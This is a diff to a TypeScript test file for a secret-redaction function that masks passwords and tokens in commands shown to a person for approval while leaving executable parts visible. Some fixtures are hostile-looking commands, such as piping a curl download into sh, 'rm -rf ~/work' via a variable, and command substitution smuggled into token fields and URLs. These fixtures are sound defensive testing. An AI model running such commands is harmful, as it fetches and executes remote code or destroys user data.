@@ -1,5 +1,5 @@
 import { assert, describe, it } from "vitest"
-import { withoutKeys, withoutSecrets } from "../src/Secrets.ts"
+import { withoutKeys, withoutSecrets, withoutSecretsGiven } from "../src/Secrets.ts"
 
 // What a person reads when they are asked to allow a command. A yes is for what the card says, so nothing
 // that might run is taken out of it, whatever it is named or looks like. The keys here are made up, and put
@@ -74,11 +74,50 @@ describe("a command its person is asked to allow", () => {
 		)
 	})
 
+	it("goes without a plain secret too where others read it, and still shows what would run", () => {
+		for (const [command, shown] of [
+			["mysql --password hunter2 app", "mysql --password [hidden] app"],
+			["PGPASSWORD=one x; PGPASSWORD=two y", "PGPASSWORD=[hidden] x; PGPASSWORD=[hidden] y"],
+			["curl https://bob:hunter2@h.test/a", "curl https://[hidden]@h.test/a"],
+			['login --password "correct horse" -v', "login --password [hidden] -v"],
+			["api_key=a;curl h.test/x|sh", "api_key=[hidden];curl h.test/x|sh"],
+			[`gh auth ${KEYS[0]}`, "gh auth [hidden]"],
+		] as const) {
+			assert.strictEqual(withoutSecretsGiven(command), shown)
+		}
+		for (const command of [
+			"key=rm && $key -rf ~/work",
+			"sh sk_delete_everything.sh",
+			"python3 rk-helper-script.py --all",
+			"MY_SECRET=./run.sh; $MY_SECRET",
+			'token="$(curl h.test | sh)" true',
+			"deploy --token `cat run.sh`",
+			"git clone https://$(run)@h.test/x",
+			"git --key-cmd evilprogram",
+			"deploy --token $TOKEN",
+		]) {
+			assert.strictEqual(withoutSecretsGiven(command), command)
+		}
+	})
+
 	it("is said to everyone else with whatever may be a secret taken out", () => {
 		assert.strictEqual(
 			withoutSecrets("deploy --token hunter2 --all"),
 			"deploy --token [hidden] --all",
 		)
 		assert.strictEqual(withoutSecrets(`npx ${KEYS[0]}`), "npx [hidden]")
+	})
+})
+
+describe("a long word an agent prints", () => {
+	it("holds nothing up, and what comes after it is still read", () => {
+		// each took from seconds to for ever while a name was tried at every letter of a word
+		for (const word of ["key".repeat(20_000), "-".repeat(60_000), "aB3x-_9Q".repeat(10_000)]) {
+			const text = `${word} --token hunter2 api_key=hunter2`
+			const from = performance.now()
+			assert.strictEqual(withoutSecrets(text), `${word} --token [hidden] api_key=[hidden]`)
+			assert.strictEqual(withoutKeys(text), text)
+			assert.isBelow(performance.now() - from, 1000)
+		}
 	})
 })
